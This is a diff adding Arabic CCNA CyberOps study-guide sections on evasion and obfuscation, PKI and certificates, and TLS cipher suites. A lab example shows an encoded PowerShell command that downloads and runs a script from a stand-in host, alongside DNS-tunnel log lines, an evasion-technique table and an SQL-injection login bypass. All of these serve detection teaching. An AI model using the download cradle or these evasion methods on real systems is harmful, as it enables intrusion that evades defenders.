@@ -2493,3 +2493,734 @@ input = admin' --        →  ... WHERE name = 'admin' --' AND pass = '...'   (p
 - [Lab 02-11: مشروع مناوبة SOC: فصل اختراق متعدد المراحل عن النشاط المعتمد والضجيج وتصحيح تسليم خاطئ والاستثناءات](../../../security/ccna-cybersecurity/02-security-monitoring/labs/ccnacbr-lab-02-11-soc-shift-multi-stage-intrusion/README.md) — المستوى المتقدم.
 - بنك الأسئلة: [22 سؤالاً تدريبياً أصلياً لهذا الموضوع](../../../questions/ccnacbr-200-201-v1.2/2.8.yaml)، وتظهر أيضاً في [محاكي الامتحانات](../../../exam/index.html).
 - [وحدة 02: المراقبة الأمنية (Security Monitoring)](../../../security/ccna-cybersecurity/02-security-monitoring/README.md) للشرح بالإنجليزية.
+
+
+<a id="topic-2.9"></a>
+### 2.9 — أساليب التهرب والتمويه: الأنفاق والتشفير والوكلاء (Describe evasion and obfuscation techniques, such as tunneling, encryption, and proxies)
+
+#### الشرح
+
+**التهرب (Evasion)** هو كل ما يفعله المهاجم **لتجنب الكشف** من الضوابط الأمنية (IDS وAV وEDR والـ Firewall والمحلل البشري). و**التمويه (Obfuscation)** هو جعل الكود أو البيانات أو الحركة **صعبة الفهم أو التعرف** دون تغيير وظيفتها. الهدف المشترك: المرور من الضوابط والبقاء أطول مدة ممكنة دون اكتشاف. والموضوع يذكر ثلاثة أمثلة رئيسية، ونضيف إليها الأساليب الأخرى الشائعة.
+
+**1) الـ Tunnels (Tunneling):** إخفاء بروتوكول ممنوع أو مكشوف داخل بروتوكول مسموح (2.3.c). أشهرها:
+
+- **DNS Tunnel:** بيانات مرمزة (Base32/Base64) في أسماء نطاقات فرعية، والردود في سجلات TXT أو غيرها. يعمل حتى في شبكات مغلقة لأن DNS مسموح دائماً تقريباً.
+- **ICMP Tunnel:** البيانات في الـ Payload الخاصة برسائل Echo request/reply.
+- **Tunnel HTTP/HTTPS:** أي بروتوكول داخل طلبات ويب عادية.
+- **SSH Tunnel:** إعادة توجيه Ports أو SOCKS عبر اتصال SSH مسموح.
+
+**2) التشفير (Encryption):** يخفي المحتوى عن فحص الشبكة (2.3.e)؛ C2 وتسريب عبر HTTPS بشهادات صالحة (أحياناً مجانية) يبدو كحركة ويب عادية. ويُستخدم التشفير أيضاً على مستوى الملف: **الـ Payload المشفرة أو المضغوطة (Packed/Crypted)** التي لا تُفك إلا في الذاكرة، فلا يطابق توقيع AV الملف على القرص. ومثله الأرشيف المحمي بكلمة مرور في البريد (لا تستطيع البوابة فحصه، وتُكتب كلمة المرور في نص الرسالة).
+
+**3) الوكلاء (Proxies):** وسيط يخفي المصدر الحقيقي:
+
+- **سلاسل Proxies وVPNs تجارية وTor** (2.3.d) لإخفاء عنوان المهاجم.
+- **Proxies سكنية (Residential proxies):** حركة المهاجم تخرج من عناوين منزلية حقيقية (غالباً من أجهزة مصابة أو تطبيقات تبيع الـ Bandwidth)، فتبدو كمستخدمين عاديين في البلد نفسه وتتجاوز حجب الدول والسمعة.
+- **Redirectors** أمام Server C2 الحقيقي، و**Domain fronting** (استخدام نطاق CDN مشهور في SNI ونطاق مختلف في Header Host داخل الاتصال المشفر؛ كثير من مزودي CDN الكبار قيدوا هذا الأسلوب).
+- **الخدمات السحابية المشروعة** (تخزين، أو منصات تعاون، أو Webhooks) قناةً وسيطة، فالوجهة نطاق موثوق لا يُحجب.
+- **Proxies داخلية:** جهاز مخترق داخل الشبكة يمرر الحركة إلى مقاطع أخرى (Pivoting).
+
+**4) أساليب تهرب وتمويه أخرى شائعة:**
+
+| الأسلوب | الفكرة | يتهرب من |
+|---|---|---|
+| ترميز الـ Payload (URL/Base64/Unicode/Hex) | `%27%20OR` بدل `' OR` | توقيعات IDS والـ WAF البسيطة |
+| تمويه الـ Scripts | PowerShell بـ `-EncodedCommand`، تقسيم السلاسل، أسماء متغيرات عشوائية | التوقيعات والمراجعة البشرية |
+| تجزئة الـ Packets وإعادة ترتيبها | تقسيم الـ Payload على أجزاء أو Segments متداخلة | IDS لا يعيد التجميع كما يفعل الهدف |
+| تعدد الأشكال (Polymorphism) | تغيير شكل الكود أو بصمته مع كل نسخة | التوقيعات والبصمات |
+| العيش على موارد النظام (LOLBins) | استخدام أدوات النظام الموقعة (`certutil`، `mshta`، `rundll32`، `wmic`) | قوائم السماح وتوقيعات الملفات |
+| البرامج بلا ملفات | التنفيذ في الذاكرة | فحص القرص |
+| التوقيت (Low and slow / Jitter) | أنشطة متباعدة وعشوائية | الكشف بالعتبات والانتظام |
+| التلاعب بالأدلة | مسح السجلات، Timestomping، تعطيل EDR | التحقيق والكشف |
+| التهرب من الـ Sandbox | التحقق من بيئة افتراضية، أو التأخير، أو انتظار تفاعل المستخدم | التحليل الآلي |
+| النطاقات المتغيرة | DGA، Fast flux | قوائم الحجب |
+
+**الدفاع:** الدفاع في العمق: لا يكفي أي ضابط وحده. **تطبيع الـ Payload (Normalization)** قبل الفحص في IDS والـ WAF (فك الترميز، وإعادة تجميع الأجزاء كما يفعل الهدف)؛ والرؤية على الأطراف (EDR يرى ما بعد فك التمويه، وسجلات PowerShell Script Block Logging تسجل الكود بعد فك ترميزه)؛ والتحليل السلوكي للحركة (حجوم DNS، والانتظام، والوجهات النادرة)؛ وتقييد الخروج: DNS فقط عبر Servers المؤسسة، ومنع ICMP الكبير وSSH الصادر من أجهزة المستخدمين، وفرض الـ Proxy؛ وحماية السجلات بإرسالها فوراً إلى SIEM خارج متناول المهاجم.
+
+#### مثال عملي
+
+كشف أمرين ممَوّهين في سجلات PowerShell (حدث 4104 Script block logging) والـ DNS (مختبر، تمثيلي):
+
+```text
+# Process creation (4688/Sysmon 1): obfuscated command line
+powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkA...
+
+# 4104 Script block logged after decoding
+IEX (New-Object Net.WebClient).DownloadString('http://update-cdn.example.net/s.ps1')
+
+# DNS log: tunneling pattern
+10.10.20.44 TXT  nbswy3dpeb3w64tmmq.a1.t.example.net
+10.10.20.44 TXT  mzxw6ytboi4dsmrxgm.a2.t.example.net
+10.10.20.44 TXT  onswg4tfoqqgc3tu.a3.t.example.net   (612 unique subdomains in 10 min)
+```
+
+```bash
+# decode the -enc value (UTF-16LE base64) safely, without executing it
+echo 'SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkA' | base64 -d | iconv -f UTF-16LE -t UTF-8
+# -> IEX (New-Object Net.WebClient)
+```
+
+التمويه الأول (‏`-enc` مع نافذة مخفية) أخفى أمر تنزيل وتشغيل في الذاكرة، لكن سجل الـ Script block كشفه بعد فك الترميز. والثاني DNS Tunnel: نطاقات فرعية عشوائية مرمزة بـ Base32 وطلبات TXT كثيرة لنطاق واحد. (فك الترميز يُجرى للقراءة فقط دون تنفيذ.)
+
+#### الأخطاء الشائعة
+
+- الاعتماد على توقيعات تبحث عن الصيغة الصريحة دون تطبيع.
+- السماح بـ DNS المباشر إلى أي Server خارجي.
+- عدم تفعيل سجلات PowerShell المتقدمة.
+- اعتبار الحركة إلى خدمات سحابية مشهورة آمنة بطبيعتها.
+
+#### استكشاف الأعطال
+
+- **الـ WAF لا يكشف حقناً معروفاً:** الـ Payload مرمزة مرتين أو بـ Unicode؛ فعّل التطبيع المتعدد.
+- **IDS يفوت هجوماً مجزأً:** راجع إعدادات إعادة التجميع (Policy الهدف حسب نظام التشغيل في Snort مثلاً).
+- **سجل 4104 فارغ:** الـ Policy غير مفعلة، أو استُخدم PowerShell قديم (v2) لتجاوز التسجيل؛ عطّل PowerShell v2.
+
+#### نقاط مهمة للامتحان
+
+- التهرب: تجنب الكشف؛ التمويه: جعل الكود أو الحركة صعبة التعرف دون تغيير وظيفتها.
+- الـ Tunnels (DNS وICMP وHTTP وSSH)، والتشفير (للحركة والـ Payload)، والوكلاء (Proxies وTor وRedirectors والسحابة) أمثلة رئيسية.
+- أساليب أخرى: الترميز، والتجزئة، وتعدد الأشكال، وLOLBins، وFileless، ومسح السجلات.
+- الدفاع: التطبيع، والرؤية على الأطراف، والتحليل السلوكي، وتقييد الخروج، وحماية السجلات.
+
+#### أسئلة مراجعة
+
+1. ما الفرق بين التهرب والتمويه؟
+<details><summary>الإجابة</summary>التهرب هدفه تجنب الكشف بأي وسيلة، والتمويه وسيلة تجعل الكود أو البيانات صعبة الفهم دون تغيير وظيفتها.</details>
+
+2. لماذا يُستخدم DNS كثيراً للـ Tunnels؟
+<details><summary>الإجابة</summary>لأنه مسموح تقريباً في كل الشبكات، وغالباً لا يُراقب محتواه بعناية.</details>
+
+3. كيف تكشف أمر PowerShell ممَوّهاً بـ `-EncodedCommand`؟
+<details><summary>الإجابة</summary>بسجل Script Block Logging (الحدث 4104) الذي يسجل الكود بعد فك الترميز، وبفك ترميز القيمة يدوياً للقراءة.</details>
+
+4. ما ميزة الـ Proxies السكنية للمهاجم؟
+<details><summary>الإجابة</summary>حركته تخرج من عناوين منزلية حقيقية فتبدو كمستخدمين عاديين وتتجاوز حجب الدول والسمعة.</details>
+
+5. ما هو تطبيع الـ Payload (Normalization) ولماذا يهم؟
+<details><summary>الإجابة</summary>فك الترميز وإعادة تجميع الأجزاء قبل الفحص، حتى تطابق التوقيعات الشكل الحقيقي الذي سيفسره الهدف.</details>
+
+#### اللابات وبنك الأسئلة
+
+- [Lab 02-02: رؤية البيانات: الالتقاط قبل وبعد ACLs وPAT وGRE وIPsec وTLS والـ Load Balancer وP2P وحركة شبيهة بـ Tor](../../../security/ccna-cybersecurity/02-security-monitoring/labs/ccnacbr-lab-02-02-data-visibility-impacts/README.md) — المستوى الأساسي.
+- [Lab 02-09: صيد التهرب والتمويه: الـ DNS tunnels والـ ICMP tunnels وC2 المشفر والـ Proxies المارقة وTor وP2P والـ Encapsulation في VXLAN والمعاملات المرمّزة](../../../security/ccna-cybersecurity/02-security-monitoring/labs/ccnacbr-lab-02-09-evasion-tunneling-obfuscation/README.md) — المستوى المتوسط.
+- [Lab 02-11: مشروع مناوبة SOC: فصل اختراق متعدد المراحل عن النشاط المعتمد والضجيج وتصحيح تسليم خاطئ والاستثناءات](../../../security/ccna-cybersecurity/02-security-monitoring/labs/ccnacbr-lab-02-11-soc-shift-multi-stage-intrusion/README.md) — المستوى المتقدم.
+- بنك الأسئلة: [22 سؤالاً تدريبياً أصلياً لهذا الموضوع](../../../questions/ccnacbr-200-201-v1.2/2.9.yaml)، وتظهر أيضاً في [محاكي الامتحانات](../../../exam/index.html).
+- [وحدة 02: المراقبة الأمنية (Security Monitoring)](../../../security/ccna-cybersecurity/02-security-monitoring/README.md) للشرح بالإنجليزية.
+
+<a id="topic-2.10"></a>
+### 2.10 — أثر الشهادات على الأمن: PKI والتبادل العام والخاص والتشفير غير المتماثل والمتماثل (Describe the impact of certificates on security (including PKI, public/private crossing the network, asymmetric/symmetric))
+
+#### الشرح
+
+**التشفير المتماثل (Symmetric encryption):** **مفتاح واحد** للتشفير وفك التشفير، يملكه الطرفان. سريع جداً ومناسب لتشفير كميات كبيرة من البيانات. أمثلة: **AES** (128/192/256 بت، بأنماط مثل GCM التي توفر السرية والسلامة معاً)، و**ChaCha20-Poly1305**. القديمة والضعيفة: DES و3DES وRC4. **مشكلته الجوهرية: توزيع المفتاح** (كيف يصل المفتاح السري إلى الطرف الآخر عبر شبكة غير آمنة؟)، وعدد المفاتيح يكبر سريعاً: n(n−1)/2 مفتاحاً لـ n طرفاً.
+
+**التشفير غير المتماثل (Asymmetric / Public-key encryption):** **زوج مفاتيح** مرتبطان رياضياً: **مفتاح عام (Public key)** يُنشر لأي أحد، و**مفتاح خاص (Private key)** يبقى سرياً عند صاحبه **ولا يغادره أبداً**. ما يُشفر بأحدهما لا يُفك إلا بالآخر. أمثلة: **RSA** (2048 بت فأكثر حالياً)، و**ECC** مثل ECDSA وEd25519 (مفاتيح أقصر بقوة مماثلة)، و**Diffie-Hellman/ECDHE** لتبادل المفاتيح. وهو أبطأ بكثير من المتماثل. استخداماته:
+
+| الاستخدام | ما يُستخدم | النتيجة |
+|---|---|---|
+| السرية | التشفير بالمفتاح **العام للمستقبل** | فقط صاحب المفتاح الخاص يفك |
+| التوقيع الرقمي | التوقيع بالمفتاح **الخاص للمرسل** (على بصمة البيانات) | أي أحد يتحقق بالمفتاح العام: الأصالة والسلامة وعدم الإنكار |
+| تبادل المفاتيح | DH/ECDHE | يتفق الطرفان على سر مشترك دون إرساله |
+
+**ما يعبر الشبكة وما لا يعبرها (Public/private crossing the network):** هذه نقطة امتحانية مهمة. **المفتاح العام يعبر الشبكة بحرية** (داخل الشهادة)، ولا ضرر من التقاطه. **المفتاح الخاص لا يعبر الشبكة أبداً** في التشغيل السليم؛ يبقى على الـ Server (ويُفضل في وحدة حماية عتادية HSM أو مخزن محمي). وفي TLS الحديث **لا يعبر مفتاح الـ Session المتماثل أيضاً**: يُشتق لدى الطرفين من تبادل ECDHE. فإن وجدت مفتاحاً خاصاً في التقاط حركة أو في مستودع شيفرة أو في بريد، فهذه **حادثة اختراق للمفتاح** تستلزم إلغاء الشهادة وإصدار زوج جديد.
+
+**النموذج الهجين:** يجمع TLS بين الاثنين: غير المتماثل (الشهادة والتوقيع) لـ **المصادقة**، وECDHE لـ **الاتفاق على المفتاح**، ثم المتماثل (AES-GCM) لـ **تشفير البيانات** بسرعة.
+
+**البنية التحتية للمفتاح العام (PKI – Public Key Infrastructure):** تجيب عن السؤال: **كيف أثق أن هذا المفتاح العام يخص example.com فعلاً وليس مهاجماً؟** الجواب: **الشهادة الرقمية (X.509)**: وثيقة تربط المفتاح العام بهوية، **موقعة من سلطة شهادات (CA – Certificate Authority)** موثوقة. مكونات PKI:
+
+- **Root CA:** أعلى الثقة؛ شهادتها ذاتية التوقيع ومثبتة مسبقاً في **مخزن الثقة (Trust store)** في أنظمة التشغيل والمتصفحات؛ تُحفظ غالباً غير متصلة بالشبكة.
+- **Intermediate/Issuing CA:** تصدر شهادات النهاية، موقعة من الـ Root؛ فيتكون **سلسلة الثقة (Chain of trust)**: شهادة النهاية ← الوسيطة ← الـ Root.
+- **سلطة التسجيل (RA):** تتحقق من هوية الطالب.
+- **طلب توقيع الشهادة (CSR):** يحمل المفتاح العام والهوية، ويُنشأ مع المفتاح الخاص على الـ Server.
+- **الإلغاء (Revocation):** إن سُرق المفتاح الخاص، تُلغى الشهادة قبل انتهائها عبر **CRL** (قائمة الشهادات الملغاة) أو **OCSP** (استعلام فوري، ومع OCSP stapling يقدم الـ Server الرد بنفسه).
+- **Certificate Transparency:** سجلات عامة لكل الشهادات الصادرة من الـ CAs العامة، تساعد على كشف الشهادات المصدرة خطأً لنطاقك.
+
+**أثر الشهادات على الأمن (الوجهان):**
+
+| الأثر الإيجابي | الأثر على المراقبة والمخاطر |
+|---|---|
+| مصادقة الـ Server (ومنع MITM) | التشفير يحجب رؤية IDS والـ Proxy (2.3.e) |
+| سرية وسلامة الاتصالات | المهاجمون يحصلون على شهادات صالحة مجاناً لمواقع الـ Phishing والـ C2؛ «القفل» لا يعني أن الموقع آمن |
+| توقيع الكود (Code signing) يثبت مصدر البرنامج | سرقة مفاتيح توقيع الكود تجعل البرامج الضارة «موقعة وموثوقة» |
+| mTLS ومصادقة الأجهزة والمستخدمين بالشهادات (802.1X، VPN) | انتهاء شهادة منسية يسبب انقطاعات كبيرة |
+| بريد موقع ومشفر (S/MIME) | فك التشفير المؤسسي يتطلب CA داخلية في مخزن الثقة؛ إن اختُرقت صارت أداة MITM مثالية |
+| | شهادات ذاتية التوقيع أو مخزن ثقة ملوث بـ Root CA مزيفة أضافها برنامج ضار |
+
+#### مثال عملي
+
+فحص سلسلة شهادة موقع في المختبر والتحقق من الإلغاء:
+
+```bash
+openssl s_client -connect www.corp.example.com:443 -servername www.corp.example.com -showcerts </dev/null 2>/dev/null \
+ | grep -E "^ *[0-9] s:|^ *i:|Verify return code"
+openssl x509 -in leaf.pem -noout -subject -issuer -dates -ext subjectAltName,keyUsage,extendedKeyUsage
+openssl ocsp -issuer intermediate.pem -cert leaf.pem -url http://ocsp.ca.example.com -resp_text | grep "Cert Status"
+```
+
+```text
+ 0 s:CN = www.corp.example.com
+   i:CN = Example Issuing CA 2
+ 1 s:CN = Example Issuing CA 2
+   i:CN = Example Root CA
+Verify return code: 0 (ok)
+subject=CN = www.corp.example.com
+issuer=CN = Example Issuing CA 2
+notBefore=Oct  1 00:00:00 2026 GMT
+notAfter=Dec 30 23:59:59 2027 GMT
+X509v3 Subject Alternative Name: DNS:www.corp.example.com, DNS:corp.example.com
+X509v3 Extended Key Usage: TLS Web Server Authentication
+Cert Status: good
+```
+
+(المخرجات تمثيلية.) السلسلة كاملة (النهاية ← الوسيطة ← الـ Root الموثوق)، والاسم في SAN يطابق، والاستخدام مناسب للـ Server، والحالة غير ملغاة. لو كان `Verify return code: 19 (self signed certificate in certificate chain)` أو كانت الحالة `revoked`، فعلى المحلل التحقيق: إعداد خاطئ أم MITM؟
+
+#### الأخطاء الشائعة
+
+- القول إن المفتاح الخاص يُرسل إلى العميل في الـ Handshake؛ الذي يُرسل هو الشهادة بالمفتاح العام.
+- اعتبار قفل HTTPS دليلاً على شرعية الموقع.
+- الخلط بين التشفير بالمفتاح العام (للسرية) والتوقيع بالمفتاح الخاص (للأصالة).
+- إهمال الإلغاء ومراقبة انتهاء الشهادات.
+
+#### استكشاف الأعطال
+
+- **«unable to get local issuer certificate»:** الـ Server لا يرسل الشهادة الوسيطة، أو الـ Root غير موجود في مخزن الثقة.
+- **«certificate has expired»:** جدد الشهادة، واعتمد مراقبة آلية للانتهاء.
+- **عدم تطابق الاسم:** الاسم المطلوب غير موجود في SAN (المتصفحات الحديثة تعتمد على SAN لا CN).
+- **كل المواقع تُظهر مُصدراً واحداً غير متوقع:** فك تشفير مؤسسي أو MITM أو Root CA مزيفة في مخزن الثقة؛ تحقق فوراً.
+
+#### نقاط مهمة للامتحان
+
+- المتماثل: مفتاح واحد، سريع، مشكلته توزيع المفتاح (AES). غير المتماثل: زوج عام/خاص، أبطأ، يحل التوزيع والتوقيع (RSA وECC).
+- المفتاح العام يعبر الشبكة داخل الشهادة؛ الخاص لا يغادر صاحبه أبداً.
+- التشفير للسرية بالمفتاح العام للمستقبل؛ التوقيع بالمفتاح الخاص للمرسل.
+- PKI: Root CA وIntermediate CA وCSR وCRL/OCSP وسلسلة الثقة؛ والشهادات تحمي وتحجب الرؤية في آن.
+
+#### أسئلة مراجعة
+
+1. أي مفتاح يُستخدم لتشفير رسالة لا يقرؤها إلا المستقبل؟
+<details><summary>الإجابة</summary>المفتاح العام للمستقبل، فلا يفكها إلا مفتاحه الخاص.</details>
+
+2. لماذا يستخدم TLS التشفير المتماثل للبيانات رغم وجود غير المتماثل؟
+<details><summary>الإجابة</summary>لأن المتماثل أسرع بكثير لتشفير كميات كبيرة، ويُستخدم غير المتماثل للمصادقة وتبادل المفاتيح فقط.</details>
+
+3. ما الذي يعبر الشبكة في TLS Handshake: المفتاح العام أم الخاص؟
+<details><summary>الإجابة</summary>المفتاح العام داخل الشهادة؛ المفتاح الخاص لا يعبر الشبكة أبداً.</details>
+
+4. ما وظيفة OCSP؟
+<details><summary>الإجابة</summary>التحقق الفوري من حالة إلغاء الشهادة لدى الـ CA.</details>
+
+5. لماذا لا يدل قفل HTTPS على أمان الموقع؟
+<details><summary>الإجابة</summary>لأن المهاجمين يحصلون بسهولة على شهادات صالحة لنطاقاتهم؛ القفل يثبت التشفير والتحقق من النطاق فقط، لا نية صاحبه.</details>
+
+#### اللابات وبنك الأسئلة
+
+- [Lab 02-05: أساسيات PKI وTLS: بناء CA مختبرية من مستويين وقراءة X.509 وPKCS ومقارنة Cipher suites في TLS 1.2 و1.3](../../../security/ccna-cybersecurity/02-security-monitoring/labs/ccnacbr-lab-02-05-pki-tls-certificate-components/README.md) — المستوى الأساسي.
+- [Lab 02-10: استكشاف أعطال TLS والشهادات: عشر شهادات معطوبة وخمس تذاكر Server](../../../security/ccna-cybersecurity/02-security-monitoring/labs/ccnacbr-lab-02-10-tls-certificate-troubleshooting/README.md) — المستوى المتوسط.
+- [Lab 02-13: حادثة PKI: فحص TLS المعتمد مقابل MITM ضار مقابل شهادة صادرة خطأً — الاسم نفسه وأربع هويات](../../../security/ccna-cybersecurity/02-security-monitoring/labs/ccnacbr-lab-02-13-pki-incident-tls-interception/README.md) — المستوى المتقدم.
+- بنك الأسئلة: [22 سؤالاً تدريبياً أصلياً لهذا الموضوع](../../../questions/ccnacbr-200-201-v1.2/2.10.yaml)، وتظهر أيضاً في [محاكي الامتحانات](../../../exam/index.html).
+- [وحدة 02: المراقبة الأمنية (Security Monitoring)](../../../security/ccna-cybersecurity/02-security-monitoring/README.md) للشرح بالإنجليزية.
+- الأساس في كتاب CCST: [الموضوع 1.4 مبادئ التشفير](../ccst-cybersecurity-100-160/01-essential-security-principles.md#topic-1.4).
+
+
+<a id="topic-2.11.a"></a>
+### 2.11.a — مجموعة الشيفرات (Cipher-suite)
+
+#### الشرح
+
+الموضوع 2.11 يطلب **التعرف على مكونات الشهادات والاتصال الآمن في سيناريو معطى**: أن تنظر إلى مخرجات أداة أو التقاط أو شهادة فتحدد كل مكون ودوره وهل هو قوي أم ضعيف. أولها **مجموعة الشيفرات (Cipher suite)**: مجموعة الخوارزميات التي يتفق عليها العميل والـ Server لتأمين اتصال TLS. يرسل العميل في رسالة **ClientHello** قائمة بالمجموعات التي يدعمها مرتبة حسب تفضيله، ويختار الـ Server واحدة ويعلنها في **ServerHello**.
+
+**تشريح اسم المجموعة في TLS 1.2:**
+
+```text
+TLS _ ECDHE _ RSA _ WITH _ AES_256_GCM _ SHA384
+      |        |            |            |
+      |        |            |            +-- hash for PRF/MAC (here the PRF; GCM itself provides integrity)
+      |        |            +-- bulk symmetric encryption: algorithm, key size, mode
+      |        +-- authentication: certificate/signature type of the server
+      +-- key exchange
+```
+
+| المكون | الوظيفة | قوي/موصى به | ضعيف/مرفوض |
+|---|---|---|---|
+| تبادل المفاتيح | الاتفاق على السر المشترك | ECDHE، DHE (سرية أمامية) | RSA key transport (بلا سرية أمامية)، DH بمعاملات صغيرة، EXPORT |
+| المصادقة | إثبات هوية الـ Server | ECDSA، RSA (‏2048+) | anon/NULL (بلا مصادقة) |
+| التشفير المتماثل | تشفير البيانات | AES-GCM، ChaCha20-Poly1305 (AEAD) | RC4، DES، 3DES، NULL، EXPORT؛ وأنماط CBC أقل تفضيلاً |
+| الـ Hash | الـ PRF والسلامة | SHA-256، SHA-384 | MD5، SHA-1 |
+
+**في TLS 1.3** تغيرت البنية: الاسم يحمل **فقط** خوارزمية التشفير المتماثل والـ Hash، مثل `TLS_AES_128_GCM_SHA256` و`TLS_AES_256_GCM_SHA384` و`TLS_CHACHA20_POLY1305_SHA256`. أما تبادل المفاتيح (دائماً (EC)DHE بسرية أمامية) فيُتفاوض عليه في امتداد `key_share` و`supported_groups`، والمصادقة في امتداد `signature_algorithms`. وأُزيلت كل الخوارزميات الضعيفة (RSA key transport وRC4 وCBC وSHA-1 في التوقيع وغيرها)، فالمجموعات المسموحة قليلة وكلها AEAD.
+
+**لماذا يهم المحلل؟**
+
+- **تقييم الثغرات والامتثال:** Server يقبل RC4 أو 3DES أو EXPORT عرضة لهجمات معروفة (مثل SWEET32 على 3DES، وFREAK وLogjam على EXPORT).
+- **الكشف:** قائمة المجموعات التي يقدمها العميل وترتيبها جزء من **بصمة JA3** (مع الإصدار والامتدادات والمنحنيات)؛ أداة ضارة تقدم قائمة غريبة تختلف عن متصفحات المؤسسة.
+- **هجمات الخفض (Downgrade):** مهاجم وسيط يحاول إجبار الطرفين على مجموعة أضعف؛ TLS 1.3 يحمي من ذلك بآلية في الـ Handshake.
+- **فك التشفير بالمفتاح الخاص:** مع RSA key transport، من يملك المفتاح الخاص للـ Server يستطيع فك حركة **مسجلة سابقاً**؛ مع ECDHE لا (السرية الأمامية، 2.11.c).
+
+#### مثال عملي
+
+سيناريو: تقرير فحص يُظهر مجموعات Server قديم في المختبر. حدد المكونات والمخاطر:
+
+```bash
+nmap --script ssl-enum-ciphers -p 443 10.10.30.40
+```
+
+```text
+| ssl-enum-ciphers:
+|   TLSv1.0:
+|     ciphers:
+|       TLS_RSA_WITH_3DES_EDE_CBC_SHA (rsa 2048) - C
+|       TLS_RSA_WITH_RC4_128_SHA (rsa 2048) - F
+|   TLSv1.2:
+|     ciphers:
+|       TLS_ECDHE_RSA_WITH_AES_256_GCM_SHA384 (secp256r1) - A
+|       TLS_RSA_WITH_AES_128_CBC_SHA (rsa 2048) - A
+|_  least strength: F
+```
+
+(المخرجات تمثيلية.) التحليل: `TLS_RSA_WITH_RC4_128_SHA`: تبادل RSA بلا سرية أمامية + RC4 مكسور + SHA-1 = **مرفوض**. `3DES_EDE_CBC`: عرضة لـ SWEET32. `TLS_RSA_WITH_AES_128_CBC_SHA`: تشفير مقبول لكن بلا سرية أمامية وبنمط CBC. `TLS_ECDHE_RSA_WITH_AES_256_GCM_SHA384`: تبادل ECDHE (سرية أمامية) ومصادقة RSA وAES-256-GCM وSHA-384 = **الموصى به**. التوصية: تعطيل TLS 1.0 وكل المجموعات عدا ECDHE مع AEAD، وتفعيل TLS 1.3.
+
+#### الأخطاء الشائعة
+
+- قراءة `RSA` في الاسم دائماً على أنه تبادل المفاتيح؛ في `ECDHE_RSA` هو المصادقة فقط.
+- البحث عن تبادل المفاتيح في اسم مجموعة TLS 1.3.
+- اعتبار AES كافياً دون النظر إلى النمط والإصدار وتبادل المفاتيح.
+- ترك مجموعات قديمة «للتوافق» دون حاجة موثقة.
+
+#### استكشاف الأعطال
+
+- **عميل قديم لا يتصل بعد التقوية:** لا يدعم أي مجموعة مشتركة (رسالة `handshake_failure`)؛ حدّث العميل بدل إعادة المجموعات الضعيفة، أو اعزله باستثناء موثق.
+- **الـ Server يختار مجموعة ضعيفة رغم دعم الأقوى:** ترتيب التفضيل في الـ Server غير مضبوط؛ فعّل تفضيل ترتيب الـ Server.
+- **أداة الفحص تُظهر نتائج مختلفة عن المتصفح:** الموازن أو الـ CDN أمام الـ Server له إعداد TLS خاص.
+
+#### نقاط مهمة للامتحان
+
+- مجموعة الشيفرات في TLS 1.2: تبادل المفاتيح + المصادقة + التشفير المتماثل ونمطه + الـ Hash.
+- في TLS 1.3 الاسم يحمل التشفير والـ Hash فقط، وكل المجموعات AEAD بسرية أمامية.
+- قوي: ECDHE وAES-GCM وChaCha20-Poly1305 وSHA-256/384. ضعيف: RC4 وDES/3DES وMD5 وSHA-1 وEXPORT وNULL.
+- العميل يعرض في ClientHello والـ Server يختار في ServerHello.
+
+#### أسئلة مراجعة
+
+1. في `TLS_ECDHE_ECDSA_WITH_AES_128_GCM_SHA256`، ما دور ECDSA؟
+<details><summary>الإجابة</summary>المصادقة: نوع توقيع شهادة الـ Server.</details>
+
+2. لماذا يُعد `TLS_RSA_WITH_AES_256_CBC_SHA256` أضعف من نظيرتها بـ ECDHE؟
+<details><summary>الإجابة</summary>لأن تبادل المفاتيح بـ RSA لا يوفر سرية أمامية، فاختراق المفتاح الخاص لاحقاً يكشف الحركة المسجلة سابقاً (إضافة إلى أن CBC أقل تفضيلاً من GCM).</details>
+
+3. ما المكونات التي يحملها اسم مجموعة TLS 1.3؟
+<details><summary>الإجابة</summary>خوارزمية التشفير المتماثل ونمطها والـ Hash فقط، مثل TLS_AES_128_GCM_SHA256.</details>
+
+4. في أي رسالة يختار الـ Server مجموعة الشيفرات؟
+<details><summary>الإجابة</summary>ServerHello.</details>
+
+5. اذكر ثلاث خوارزميات يجب ألا تظهر في مجموعات Server حديث.
+<details><summary>الإجابة</summary>RC4 و3DES وMD5 (وكذلك DES وNULL وEXPORT).</details>
+
+#### اللابات وبنك الأسئلة
+
+- [Lab 02-05: أساسيات PKI وTLS: بناء CA مختبرية من مستويين وقراءة X.509 وPKCS ومقارنة Cipher suites في TLS 1.2 و1.3](../../../security/ccna-cybersecurity/02-security-monitoring/labs/ccnacbr-lab-02-05-pki-tls-certificate-components/README.md) — المستوى الأساسي.
+- [Lab 02-10: استكشاف أعطال TLS والشهادات: عشر شهادات معطوبة وخمس تذاكر Server](../../../security/ccna-cybersecurity/02-security-monitoring/labs/ccnacbr-lab-02-10-tls-certificate-troubleshooting/README.md) — المستوى المتوسط.
+- [Lab 02-13: حادثة PKI: فحص TLS المعتمد مقابل MITM ضار مقابل شهادة صادرة خطأً — الاسم نفسه وأربع هويات](../../../security/ccna-cybersecurity/02-security-monitoring/labs/ccnacbr-lab-02-13-pki-incident-tls-interception/README.md) — المستوى المتقدم.
+- بنك الأسئلة: [22 سؤالاً تدريبياً أصلياً لهذا الموضوع](../../../questions/ccnacbr-200-201-v1.2/2.11.a.yaml)، وتظهر أيضاً في [محاكي الامتحانات](../../../exam/index.html).
+- [وحدة 02: المراقبة الأمنية (Security Monitoring)](../../../security/ccna-cybersecurity/02-security-monitoring/README.md) للشرح بالإنجليزية.
+
+<a id="topic-2.11.b"></a>
+### 2.11.b — شهادات X.509 (X.509 certificates)
+
+#### الشرح
+
+**X.509** هو المعيار (من ITU-T، ويصفه للإنترنت RFC 5280) الذي يحدد **صيغة الشهادة الرقمية** المستخدمة في TLS وS/MIME وتوقيع الكود و802.1X وغيرها. الإصدار المستخدم عملياً هو **v3** لأنه يدعم **الامتدادات (Extensions)**. وتُرمّز الشهادة بـ ASN.1/DER (ثنائي)، وتُعرض غالباً بصيغة **PEM** (نص Base64 بين `-----BEGIN CERTIFICATE-----` و`-----END CERTIFICATE-----`).
+
+**الحقول الأساسية:**
+
